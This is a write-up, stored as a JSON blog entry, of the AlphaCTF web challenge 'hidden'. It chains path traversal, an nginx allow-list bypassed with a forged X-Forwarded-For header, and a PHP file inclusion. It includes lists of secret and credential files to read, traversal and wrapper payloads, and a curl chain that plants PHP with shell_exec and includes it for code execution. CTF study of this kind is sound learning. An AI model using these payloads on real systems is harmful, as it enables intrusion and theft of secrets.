@@ -1,0 +1,598 @@
+{
+  "id": "hidden",
+  "title": "hidden",
+  "slug": "hidden",
+  "category": "ctf",
+  "tags": [
+    "web",
+    "lfi",
+    "path-traversal",
+    "nginx",
+    "access-control"
+  ],
+  "difficulty": "Medium",
+  "date": "2026-12-14",
+  "platform": "AlphaCTF",
+  "summary": "A path traversal in a Flask notes app that looks like the whole challenge, and isn't. Reading /etc/nginx/nginx.conf through it exposes a second, unlinked PHP app behind an IP allow-list that set_real_ip_from 0.0.0.0/0 makes worthless, and a second file inclusion there reads the flag out of the container environment.",
+  "content": [
+    {
+      "type": "paragraph",
+      "text": "**hidden** — AlphaCTF · onsite · web · Medium · `hidden-c12dcbd1f628.challs.alphabit.club:9305`"
+    },
+    {
+      "type": "paragraph",
+      "text": "*hidden* is a ctf chall in alphactf (local onsite ctf, ofc no ai is allowed), well basically its medium challenge its process is easy the hard part was not finding the vulnerability but get some pieces together"
+    },
+    {
+      "type": "heading",
+      "level": 2,
+      "text": "The chain"
+    },
+    {
+      "type": "diagram",
+      "steps": [
+        {
+          "title": "Path traversal in the Flask notes app",
+          "description": "?note_id= is concatenated onto a filesystem path with no normalisation, so it reads any file on the box."
+        },
+        {
+          "title": "Read /etc/nginx/nginx.conf",
+          "description": "Not /etc/passwd — the config is the loot. It discloses a second app nobody linked to."
+        },
+        {
+          "title": "A hidden vhost: php.localhost → php-app:80",
+          "description": "Guarded by allow 127.0.0.1 / allow 192.168.0.0/16 / deny all."
+        },
+        {
+          "title": "Defeat the allow-list with one header",
+          "description": "set_real_ip_from 0.0.0.0/0 makes $remote_addr client-controlled. X-Forwarded-For: 127.0.0.1 satisfies the ACL."
+        },
+        {
+          "title": "Second file inclusion in the PHP app",
+          "description": "?page= takes an absolute path directly — no traversal, no suffix to defeat."
+        },
+        {
+          "title": "?page=/proc/self/environ",
+          "description": "The PHP container's environment holds the flag."
+        }
+      ]
+    },
+    {
+      "type": "heading",
+      "level": 2,
+      "text": "The notes app"
+    },
+    {
+      "type": "paragraph",
+      "text": "ok the challenge is a notes app like we can see below"
+    },
+    {
+      "type": "image",
+      "src": "/screenshots/hidden/01-notes-app.webp",
+      "alt": "The whole visible attack surface: create a note, read a note."
+    },
+    {
+      "type": "paragraph",
+      "text": "we can create a note, and we see it, simple features, and here we see params `?note_id=<note-id>`"
+    },
+    {
+      "type": "image",
+      "src": "/screenshots/hidden/02-note-created.webp",
+      "alt": "The note id comes back as a UUID in the URL, and is echoed into the page."
+    },
+    {
+      "type": "paragraph",
+      "text": "first instincts tries path traversal `../../../etc/passwd` , booooom worked,"
+    },
+    {
+      "type": "image",
+      "src": "/screenshots/hidden/03-traversal-passwd.webp",
+      "alt": "?note_id=../../../etc/passwd — the parameter reaches the read untouched."
+    },
+    {
+      "type": "paragraph",
+      "text": "here i thought like what ?? is this chall that easy ??"
+    },
+    {
+      "type": "heading",
+      "level": 3,
+      "text": "Why the first instinct was right"
+    },
+    {
+      "type": "paragraph",
+      "text": "The tell is in the response, not the request. The app echoes the id back **verbatim** into the page title and the `ID:` field. A real lookup key (a UUID in a dict, a row id in SQLite) gets validated, or at minimum fails closed on a value shaped like `../../../etc/passwd`. A value that survives untouched into the output is usually a value that was never parsed — it was concatenated onto something."
+    },
+    {
+      "type": "paragraph",
+      "text": "No source was given here, so the exact sink stays unconfirmed, but the behaviour matches the classic shape:"
+    },
+    {
+      "type": "code",
+      "language": "python",
+      "code": "# the vulnerable pattern (inferred, not recovered from source)\npath = os.path.join(NOTES_DIR, request.args[\"note_id\"])\nreturn render_template(\"note.html\", body=open(path).read())"
+    },
+    {
+      "type": "paragraph",
+      "text": "`os.path.join` is the trap people miss: it does **not** sanitise. Worse, if the attacker value starts with `/`, join *discards the prefix entirely* — `os.path.join(\"/app/notes\", \"/etc/passwd\")` returns `/etc/passwd`. So both `../../../etc/passwd` and a bare absolute path tend to work on the same sink. Remember that, it comes back in part 5."
+    },
+    {
+      "type": "note",
+      "noteType": "info",
+      "text": "Three `../` was enough, which puts the notes directory about two levels under `/`. Extra `../` beyond root is harmless (`/..` is `/`), so when you don't know the depth, **over-shoot**: `../../../../../../etc/passwd` works from anywhere and costs nothing."
+    },
+    {
+      "type": "heading",
+      "level": 2,
+      "text": "Where is my beloved flag?"
+    },
+    {
+      "type": "paragraph",
+      "text": "sooo i start reading, where is my beloved flag ?"
+    },
+    {
+      "type": "paragraph",
+      "text": "no flag ? mmmmm i start enumerating files i can read, but i was bad at remembering and enumerating files, i readed `/etc/shadow`, `/proc/self/environ` ......"
+    },
+    {
+      "type": "heading",
+      "level": 3,
+      "text": "The list I should have had memorised"
+    },
+    {
+      "type": "paragraph",
+      "text": "This is the part worth stealing. When you get an arbitrary read on a containerised web challenge there is a fixed order that pays. Don't improvise it under time pressure."
+    },
+    {
+      "type": "paragraph",
+      "text": "**Tier 1 — identify where you are** (always, first, 4 requests)"
+    },
+    {
+      "type": "code",
+      "language": "text",
+      "code": "/proc/self/environ    env vars - secrets, DB creds, FLAG= directly.\n                      NUL-separated, so view it raw.\n/proc/self/cmdline    the exact command that started the app\n                      -> tells you the source file path\n/proc/self/cwd/       the working dir; combine with cmdline\n                      to guess source paths\n/etc/hostname         container name, often leaks the service\n                      name (php-app, db, ...)"
+    },
+    {
+      "type": "paragraph",
+      "text": "**Tier 2 — the map.** This is what solved the challenge."
+    },
+    {
+      "type": "code",
+      "language": "text",
+      "code": "/etc/nginx/nginx.conf                upstreams, vhosts, ACLs - every\n                                     service you can't see from outside\n/etc/nginx/conf.d/*.conf             same, when the main conf only\n/etc/nginx/sites-enabled/default     include()s other files\n/etc/apache2/sites-enabled/\n   000-default.conf                  apache equivalent\n/etc/supervisord.conf                which processes run in this container\n/app/docker-compose.yml              the whole topology, sometimes env\n/docker-compose.yml                  with secrets in it"
+    },
+    {
+      "type": "paragraph",
+      "text": "**Tier 3 — neighbours and source**"
+    },
+    {
+      "type": "code",
+      "language": "text",
+      "code": "/proc/net/tcp            listening + established sockets, in HEX:\n/proc/net/tcp6           0100007F:1F90 = 127.0.0.1:8080\n/proc/net/arp            other hosts the container has talked to\n/proc/net/fib_trie       its subnet\n/etc/hosts               linked container names\n/etc/resolv.conf         the DNS search domain\n/app/app.py              the source - but ONLY once cmdline\n/var/www/html/index.php  told you the path. don't guess first."
+    },
+    {
+      "type": "paragraph",
+      "text": "**Tier 4 — the ones that feel right and almost never are.** `/etc/shadow` is root-only; your web user is `www-data` or `nobody`, so a successful read means the app runs as root, which is itself worth noting. `/flag`, `/flag.txt`, `/root/flag.txt` are free to try — 3 requests — but a challenge with two containers rarely puts the flag in the one you can already read."
+    },
+    {
+      "type": "note",
+      "noteType": "warning",
+      "text": "**Config before source.** I burned time guessing source-code paths before reading the config. Source needs a path you have to *guess*; config lives at a path you *know* — and on a multi-container challenge the config is the only thing that tells you the other containers exist."
+    },
+    {
+      "type": "heading",
+      "level": 2,
+      "text": "Reading what I actually have"
+    },
+    {
+      "type": "paragraph",
+      "text": "sooo then i went to some config files, well since i saw nginx header in the burp response, i went to `/etc/nginx/nginx.conf`, well that wasnt my first attemption i was tryinna read some source code like code paths of python or php ... (and that was wast of time)"
+    },
+    {
+      "type": "paragraph",
+      "text": "and after some loops and prompting author of the chall with questions , i was like lets read what we have for now and thats the nginx config file lets go understand it well"
+    },
+    {
+      "type": "paragraph",
+      "text": "and this is what came back:"
+    },
+    {
+      "type": "code",
+      "language": "nginx",
+      "code": "worker_processes  1;\nerror_log  /dev/stderr warn;\npid        /tmp/nginx.pid;\n\nevents {\n    worker_connections  1024;\n}\n\nhttp {\n    include       /etc/nginx/mime.types;\n    default_type  application/octet-stream;\n\n    client_body_temp_path /tmp/nginx/client_body;\n    proxy_temp_path       /tmp/nginx/proxy;\n    fastcgi_temp_path     /tmp/nginx/fastcgi;\n    uwsgi_temp_path       /tmp/nginx/uwsgi;\n    scgi_temp_path        /tmp/nginx/scgi;\n\n    access_log /dev/stdout;\n\n    sendfile        on;\n    keepalive_timeout  65;\n\n    set_real_ip_from 0.0.0.0/0;\n    set_real_ip_from ::/0;\n    real_ip_header X-Forwarded-For;\n\n    limit_req_zone $binary_remote_addr zone=notes_limit:10m rate=60r/m;\n    limit_req_zone $binary_remote_addr zone=php_limit:10m rate=60r/m;\n\n    # Default vhost. The h2c edge in the same pod reaches this listener over\n    # the pod network, so players land on the Notes App (Flask). The PHP app is\n    # only reachable through the explicit php.localhost vhost below.\n    server {\n        listen 80 default_server;\n        server_name localhost _;\n\n        client_max_body_size 10M;\n\n        location / {\n            limit_req zone=notes_limit burst=20 nodelay;\n            proxy_pass         http://127.0.0.1:5000;\n            proxy_set_header   Host $host;\n            proxy_set_header   X-Real-IP $remote_addr;\n            proxy_set_header   X-Forwarded-For $proxy_add_x_forwarded_for;\n            proxy_set_header   X-Forwarded-Proto $scheme;\n        }\n    }\n\n    # Internal PHP application, reachable through the shared pod network.\n    server {\n        listen 80;\n        server_name php.localhost;\n\n        client_max_body_size 10M;\n\n        location / {\n            allow 127.0.0.1;\n            allow 192.168.0.0/16;\n            deny all;\n\n            limit_req zone=php_limit burst=25 nodelay;\n            proxy_pass         http://php-app:80;\n            proxy_set_header   Host $host;\n            proxy_set_header   X-Real-IP $remote_addr;\n            proxy_set_header   X-Forwarded-For $proxy_add_x_forwarded_for;\n            proxy_set_header   X-Forwarded-Proto $scheme;\n        }\n\n        add_header X-Frame-Options \"SAMEORIGIN\" always;\n        add_header X-Content-Type-Options \"nosniff\" always;\n        add_header X-XSS-Protection \"1; mode=block\" always;\n    }\n}"
+    },
+    {
+      "type": "paragraph",
+      "text": "soo here we have a nginx config file, and we notice something juices infos, we have 2 apps behind the nginx:\n\n1. is our flask notes app we were visiting\n2. internal php app we never saw"
+    },
+    {
+      "type": "image",
+      "src": "/screenshots/hidden/architecture.svg",
+      "alt": "Two apps behind one nginx listener. Only the Host header decides which one answers."
+    },
+    {
+      "type": "paragraph",
+      "text": "soo we have internal app with `server_name: php.localhost`, an ip allow-list in front of it, and `proxy_set_header X-Real-IP $remote_addr` passing whatever nginx decided the client address was straight on to it."
+    },
+    {
+      "type": "paragraph",
+      "text": "**NEW GOAL → access internal app and exploit it**"
+    },
+    {
+      "type": "heading",
+      "level": 3,
+      "text": "Why a vhost is invisible to every fuzzer you own"
+    },
+    {
+      "type": "paragraph",
+      "text": "Both `server` blocks `listen 80`. They are not two ports and not two paths — they are two **virtual hosts**, picked apart by the `Host:` header alone. `ffuf`, `dirsearch` and `feroxbuster` all walk *paths*. No amount of directory brute force finds `php.localhost`, because it is not at a path. It is a second dimension of the attack surface, and config disclosure is the normal way you learn it exists."
+    },
+    {
+      "type": "paragraph",
+      "text": "You *can* brute force vhosts — `ffuf -H \"Host: FUZZ.localhost\"` filtering on response size — but only once you suspect a vhost split, and only with a wordlist that happens to contain `php`. Reading the config is the deterministic path."
+    },
+    {
+      "type": "heading",
+      "level": 2,
+      "text": "The ACL that isn't"
+    },
+    {
+      "type": "paragraph",
+      "text": "ok this lets craft a noice burp request and see"
+    },
+    {
+      "type": "image",
+      "images": [
+        {
+          "src": "/screenshots/hidden/06-burp-host-spoof.png",
+          "alt": "The raw request: Host: php.localhost, and X-Forwarded-For: 127.0.0.1 — the value the ACL ends up checking."
+        },
+        {
+          "src": "/screenshots/hidden/06b-php-app.png",
+          "alt": "The internal PHP web app, reached from outside. The URL is unchanged; only the Host header was."
+        }
+      ],
+      "caption": "Left: the request. Right: what answered it — a different application, same host, same port."
+    },
+    {
+      "type": "paragraph",
+      "text": "and just like that we r in an internal app. ezyy"
+    },
+    {
+      "type": "heading",
+      "level": 3,
+      "text": "Why deny all did nothing"
+    },
+    {
+      "type": "paragraph",
+      "text": "This is the real vulnerability of the challenge. The PHP vhost is \"protected\" by:"
+    },
+    {
+      "type": "code",
+      "language": "nginx",
+      "code": "location / {\n    allow 127.0.0.1;\n    allow 192.168.0.0/16;\n    deny  all;\n}"
+    },
+    {
+      "type": "paragraph",
+      "text": "and that would be fine — except the `http {}` block above it says:"
+    },
+    {
+      "type": "code",
+      "language": "nginx",
+      "code": "set_real_ip_from 0.0.0.0/0;\nset_real_ip_from ::/0;\nreal_ip_header   X-Forwarded-For;"
+    },
+    {
+      "type": "paragraph",
+      "text": "Read that as what it literally declares: **every IPv4 and IPv6 address on earth is a trusted reverse proxy**, and nginx should believe the client address those \"proxies\" report in `X-Forwarded-For`. The result is that `$remote_addr` — the variable `allow`/`deny` compares against — is a value the client sends."
+    },
+    {
+      "type": "paragraph",
+      "text": "**The ordering is the part people get wrong.** nginx runs a request through phases:"
+    },
+    {
+      "type": "code",
+      "language": "text",
+      "code": "POST_READ -> SERVER_REWRITE -> FIND_CONFIG -> REWRITE -> PREACCESS -> ACCESS -> CONTENT\n                                                             |           |\n                                      ngx_http_realip_module +           |\n                                      writes $remote_addr := XFF value   |\n                                                                         |\n                                                 ngx_http_access_module +\n                                                 reads $remote_addr\n                                                 -> allow 127.0.0.1 matches"
+    },
+    {
+      "type": "paragraph",
+      "text": "`realip` runs at `PREACCESS`. `allow`/`deny` runs at `ACCESS`. By the time the ACL looks at `$remote_addr`, realip has **already** replaced it with the header value. The ACL is not bypassed around — it is evaluated correctly, against a forged input."
+    },
+    {
+      "type": "heading",
+      "level": 4,
+      "text": "Which header actually mattered"
+    },
+    {
+      "type": "paragraph",
+      "text": "The winning request carried both `X-Real-IP: 192.168.0.1` and `X-Forwarded-For: 127.0.0.1`. Only the second did anything: `real_ip_header` is set to `X-Forwarded-For`, so `X-Real-IP` is **inert on the way in**. It is only set on the way *out* (`proxy_set_header X-Real-IP $remote_addr`) — which means the forged address is also what the PHP backend sees as its client. If `php-app` had its own \"internal only\" check reading `X-Real-IP`, it would have trusted `127.0.0.1` too. One header, both layers."
+    },
+    {
+      "type": "heading",
+      "level": 4,
+      "text": "Which value nginx picks"
+    },
+    {
+      "type": "paragraph",
+      "text": "With a multi-value `X-Forwarded-For`, realip walks the list right-to-left and stops at the first address *not* in a `set_real_ip_from` range. With `0.0.0.0/0` trusted, nothing is ever untrusted, so it walks to the **leftmost** value. A single-valued header sidesteps the question entirely — send one address, get that address."
+    },
+    {
+      "type": "heading",
+      "level": 4,
+      "text": "The rate limit has the same hole"
+    },
+    {
+      "type": "code",
+      "language": "nginx",
+      "code": "limit_req_zone $binary_remote_addr zone=notes_limit:10m rate=60r/m;\nlimit_req_zone $binary_remote_addr zone=php_limit:10m   rate=60r/m;"
+    },
+    {
+      "type": "paragraph",
+      "text": "`60r/m` is 1 req/s. Same spoofed variable, so rotating `X-Forwarded-For` rotates the bucket and the limit evaporates. Not needed here, but if you ever have to fuzz through a config like this, that is your answer."
+    },
+    {
+      "type": "note",
+      "noteType": "danger",
+      "text": "Outside CTF this is the same bug. `set_real_ip_from 0.0.0.0/0` is how \"admin panel restricted to localhost\" ends up reachable from the internet. The correct value is the *actual* CIDR of your load balancer, never a wildcard. If you read a config with a wildcard trusted-proxy range, treat every IP-based decision below it — ACLs, rate limits, geo rules, backend `if $remote_addr` checks — as attacker input."
+    },
+    {
+      "type": "paragraph",
+      "text": "The request, minimal form:"
+    },
+    {
+      "type": "code",
+      "language": "http",
+      "code": "GET / HTTP/1.1\nHost: php.localhost\nX-Forwarded-For: 127.0.0.1"
+    },
+    {
+      "type": "heading",
+      "level": 2,
+      "text": "Same trick, second app"
+    },
+    {
+      "type": "paragraph",
+      "text": "so let's bascule in our new app"
+    },
+    {
+      "type": "image",
+      "src": "/screenshots/hidden/07-php-page-test.png",
+      "alt": "The app documents its own sink: ?page=test resolves to pages/test.php."
+    },
+    {
+      "type": "paragraph",
+      "text": "i try the same trick again in `/?page=....` params"
+    },
+    {
+      "type": "paragraph",
+      "text": "small break here i tried directly `../../../` path traversal payloads and got error, and then i tried command injections xdddddd, and the error was we never need a path traversal or command injection in the first place just put the `/path/path/file` directly."
+    },
+    {
+      "type": "paragraph",
+      "text": "*yeah sometimes we complicate things in life and in the reality its simples* — the wisectf player"
+    },
+    {
+      "type": "heading",
+      "level": 3,
+      "text": "Why ../../../ errored but /etc/passwd worked"
+    },
+    {
+      "type": "paragraph",
+      "text": "Not a filter. A different string operation."
+    },
+    {
+      "type": "paragraph",
+      "text": "The Test page tells you the resolution rule itself: `?page=test` → `pages/test.php`. So the handler builds a path from your value. Two shapes do that, and they behave oppositely under traversal:"
+    },
+    {
+      "type": "code",
+      "language": "php",
+      "code": "include \"pages/\" . $_GET['page'] . \".php\";   // suffix appended"
+    },
+    {
+      "type": "paragraph",
+      "text": "Against that, `?page=../../../etc/passwd` becomes `pages/../../../etc/passwd.php` — the file doesn't exist, you get an include warning. That is the \"error\" I hit. The `.php` suffix is the whole problem, and historically you stripped it with a NUL byte (`%00`), **dead since PHP 5.3.4**, or with path-length truncation, **dead since PHP 5.4**. On PHP 8.3 neither exists. Against a suffix-appending include you need a wrapper (`php://filter/convert.base64-encode/resource=...`) or a file that genuinely ends in `.php`."
+    },
+    {
+      "type": "paragraph",
+      "text": "But here the absolute path worked with **no** suffix, so there is a second branch — the value reaches an include or read directly when it isn't found under `pages/`. Same prefix-discarding behaviour as part 1."
+    },
+    {
+      "type": "paragraph",
+      "text": "I never recovered the source, so the exact expression stays unconfirmed. What is proven is the observable: `?page=test` → `pages/test.php`, and `?page=/absolute/path` → that exact file."
+    },
+    {
+      "type": "heading",
+      "level": 4,
+      "text": "The diagnostic that would have saved the detour"
+    },
+    {
+      "type": "paragraph",
+      "text": "When a param looks like file inclusion, test the *shape* before the payloads. Three requests tell you everything:"
+    },
+    {
+      "type": "code",
+      "language": "text",
+      "code": "?page=/etc/passwd works\n    -> no suffix on this branch. just use absolute paths.\n\n?page=../../../etc/passwd errors, but ?page=/etc/passwd works\n    -> suffix/prefix logic, NOT a filter.\n\nboth error, but ?page=....//....//etc/passwd works\n    -> there IS a filter, and it's a non-recursive ../ strip."
+    },
+    {
+      "type": "paragraph",
+      "text": "**On the command injection detour:** a `?page=` that renders site pages is an *include* sink, not an *exec* sink. Quick tell — `;id`, `|id` and `$(id)` all produce the same \"file not found\"-class error as `?page=garbagestring`, because the whole value is being treated as a path. An exec sink behaves differently: it returns the normal page *plus* extra output, or a shell error (`sh: 1: ...: not found`) rather than a file error. Same output for every payload class means you are talking to a file API. Stop sending shell metacharacters."
+    },
+    {
+      "type": "heading",
+      "level": 2,
+      "text": "The flag"
+    },
+    {
+      "type": "paragraph",
+      "text": "soo here i start enumerating manually important file to get another clue or flag, and here i made a dump mistake i test many files and forget the important one `/proc/self/environ`, i asked the author and he was like dude remember the 1st part (the first LFI), and me in the first part i mannnnny internal files and in tehm `/proc/self/environ`, and yeah then, i tested it and solve it"
+    },
+    {
+      "type": "code",
+      "language": "http",
+      "code": "GET /?page=/proc/self/environ\nHost: php.localhost\nX-Forwarded-For: 127.0.0.1"
+    },
+    {
+      "type": "image",
+      "src": "/screenshots/hidden/08-environ-flag.png",
+      "alt": "NUL-separated, so it renders as one run-on blob. The flag is in there."
+    },
+    {
+      "type": "code",
+      "language": "text",
+      "code": "HOSTNAME=php-app-...\nPHP_CFLAGS=-fstack-protector-strong -fpic -fpie ...\nPATH=/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin\nKUBERNETES_PORT_443_TCP_PORT=443\n...\nFLAG=Alphactf{LFI_to_RFI_like_a_real_hacker!!!!!!!!!!}"
+    },
+    {
+      "type": "flag",
+      "text": "Alphactf{LFI_to_RFI_like_a_real_hacker!!!!!!!!!!}"
+    },
+    {
+      "type": "paragraph",
+      "text": "and thats it hope u enjoy it"
+    },
+    {
+      "type": "heading",
+      "level": 3,
+      "text": "Why /proc/self/environ is the first thing to read, every time"
+    },
+    {
+      "type": "paragraph",
+      "text": "Containers pass configuration as environment variables. That is the whole deployment model — `docker run -e FLAG=...`, `env:` in a k8s manifest, `environment:` in compose. So on a containerised challenge the flag is in the environment far more often than it is in a file, and when it isn't, the env still hands you DB creds, API keys and internal hostnames."
+    },
+    {
+      "type": "paragraph",
+      "text": "Two practical notes:\n\n- `/proc/self/environ` is **NUL-separated**, not newline-separated. Rendered into HTML it looks like one run-on blob, which is exactly how it appears above. Read it raw (`curl ... | tr '\\0' '\\n'`) or you will skim past the flag.\n- `/proc/self/` is **per-process**. The `self` of the web request is the PHP worker, the one with the app's env. For others, walk `/proc/1/environ` (PID 1, the entrypoint) or iterate `/proc/<pid>/environ`."
+    },
+    {
+      "type": "note",
+      "noteType": "success",
+      "text": "**The actual lesson of this challenge.** I read `/proc/self/environ` in part 1, it had no flag, and I mentally crossed it off. But `/proc/self/environ` is not one file — it is one file *per container*. Two containers, two environments. The Flask container's env had nothing; the PHP container's env had everything. When you pivot to a new host your file list resets. Every path you already tried is a path you have **not** tried there."
+    },
+    {
+      "type": "heading",
+      "level": 2,
+      "text": "The intended solve"
+    },
+    {
+      "type": "paragraph",
+      "text": "The author told me afterwards that this was not the path he built. `LFI_to_RFI` was a hint, not a flourish: the flag was meant to come out through **remote** file inclusion on the second app, not through a file read. So I went back to a fresh instance and did it his way."
+    },
+    {
+      "type": "paragraph",
+      "text": "Everything up to the internal app is unchanged — traversal, `nginx.conf`, `Host: php.localhost` with a forged `X-Forwarded-For`. The difference starts at `?page=`."
+    },
+    {
+      "type": "heading",
+      "level": 3,
+      "text": "Why the textbook RFI does not work here"
+    },
+    {
+      "type": "paragraph",
+      "text": "The usual move is to host a payload and include it by URL. The response rules that out immediately:"
+    },
+    {
+      "type": "code",
+      "language": "text",
+      "code": "?page=http://example.com/\n\nWarning: include(): php_network_getaddresses: getaddrinfo for\n         example.com failed: Try again in /app/index.php on line 189\nWarning: include(http://example.com/): Failed to open stream"
+    },
+    {
+      "type": "paragraph",
+      "text": "Read that warning carefully, because it is two findings at once. The include **was attempted** — PHP got as far as DNS. That only happens with `allow_url_include=On`. And it failed at DNS, not at policy: the container has no name resolution for the public internet and no egress. So remote inclusion is enabled and unreachable at the same time."
+    },
+    {
+      "type": "paragraph",
+      "text": "The wrappers that avoid the network are closed off separately:"
+    },
+    {
+      "type": "code",
+      "language": "text",
+      "code": "?page=data://text/plain,PD9waHAgZWNobyA5OTk5OTk7   -> Blocked: disallowed content detected.\n?page=php://filter/convert.base64-encode/...      -> Blocked: disallowed content detected.\n?page=php://input                                -> Blocked: disallowed content detected."
+    },
+    {
+      "type": "paragraph",
+      "text": "That filter is the design of the challenge. It removes every way of supplying code inline and leaves exactly one: fetch it over HTTP. Which means the payload has to be hosted **somewhere the container can reach** — and the challenge has to have given you such a place."
+    },
+    {
+      "type": "heading",
+      "level": 3,
+      "text": "The host list names it"
+    },
+    {
+      "type": "paragraph",
+      "text": "`?page=/etc/hosts` on the PHP app, read through the same inclusion:"
+    },
+    {
+      "type": "code",
+      "language": "text",
+      "code": "# Kubernetes-managed hosts file.\n127.0.0.1       localhost\n10.42.0.81      php-app-6464985498-hs4lw\n\n# Entries added by HostAliases.\n10.43.102.99    notes-nginx-app      <-- the public app, by name\n10.43.197.93    php-app"
+    },
+    {
+      "type": "note",
+      "noteType": "warning",
+      "text": "**`HostAliases` is the whole challenge in one line.** The PHP container cannot resolve `example.com`, but it *can* resolve `notes-nginx-app` — the app you have been typing into from outside. The two containers were introduced to each other on purpose."
+    },
+    {
+      "type": "paragraph",
+      "text": "So the notes app is the file host. It takes arbitrary text from anyone, stores it, and gives it back at a URL. The only question left is whether it gives it back as *code* or as *escaped HTML*."
+    },
+    {
+      "type": "heading",
+      "level": 3,
+      "text": "text/plain is the vulnerability"
+    },
+    {
+      "type": "paragraph",
+      "text": "The rendered note escapes everything — `&lt;?php` comes back as entities and would include harmlessly. But the note view takes a format parameter:"
+    },
+    {
+      "type": "code",
+      "language": "text",
+      "code": "/note?note_id=<uuid>              -> text/html,  &lt;?php ... escaped, inert\n/note?note_id=<uuid>&format=raw   -> text/plain, <?php ... verbatim, 73 bytes"
+    },
+    {
+      "type": "paragraph",
+      "text": "`format=raw` exists so you can copy a note out cleanly. It is also an attacker-writable file server with no extension check, sitting on an address the vulnerable container resolves by name."
+    },
+    {
+      "type": "heading",
+      "level": 3,
+      "text": "The chain"
+    },
+    {
+      "type": "image",
+      "src": "/screenshots/hidden/intended-rfi.svg",
+      "alt": "The intended solve: outbound RFI is dead, so the notes app becomes the payload host and the include fetches it over the pod network."
+    },
+    {
+      "type": "code",
+      "language": "bash",
+      "code": "H=hidden-<id>.challs.alphabit.club:9305\n\n# 1. write the payload into a note on the PUBLIC app\ncurl -sk -X POST \"https://$H/create\" \\\n     --form-string 'content=<?php echo shell_exec(\"id\"); echo getenv(\"FLAG\"); ?>'\n# -> 302 Location: /note?note_id=a5550b35-1347-4511-8d79-9e9e5886a36f\n\n# 2. include it from the INTERNAL app, by its internal name\ncurl -sk \"https://$H/\" \\\n     -H 'Host: php.localhost' -H 'X-Forwarded-For: 127.0.0.1' \\\n     --get --data-urlencode \\\n     'page=http://notes-nginx-app/note?note_id=a5550b35-...&format=raw'"
+    },
+    {
+      "type": "paragraph",
+      "text": "The include goes out, asks the notes app for your note, gets `text/plain` back, and parses it as PHP:"
+    },
+    {
+      "type": "code",
+      "language": "text",
+      "code": "uid=10001 gid=10001 groups=10001\nphp-app-6464985498-hs4lw\nAlphactf{LFI_to_RFI_like_a_real_hacker!!!!!!!!!!}"
+    },
+    {
+      "type": "paragraph",
+      "text": "Code execution, not a file read. And `?page=/app/index.php` read back through the same sink confirms what line 189 actually is:"
+    },
+    {
+      "type": "code",
+      "language": "php",
+      "code": "include $page;"
+    },
+    {
+      "type": "note",
+      "noteType": "success",
+      "text": "**Why both solves land on the same flag.** The flag was in the PHP container's environment the whole time. The intended path *executes* code in that container, so `getenv(\"FLAG\")` returns it. Mine *read a file* in that container, and `/proc/self/environ` is that same environment on disk. Same secret, two different primitives — which is why the file read worked without the author ever planning for it."
+    },
+    {
+      "type": "paragraph",
+      "text": "The part worth keeping is the shape of it. A file inclusion with no egress looks dead. It is only dead if you assume the payload has to come from outside — and in a multi-container setup, anything that accepts your text and serves it back at a URL is a place to put code. A notes app, a paste feature, an avatar upload, a webhook log viewer. The `format=raw` parameter is not a bug on its own; it becomes one the moment something next door will `include()` a URL."
+    }
+  ]
+}
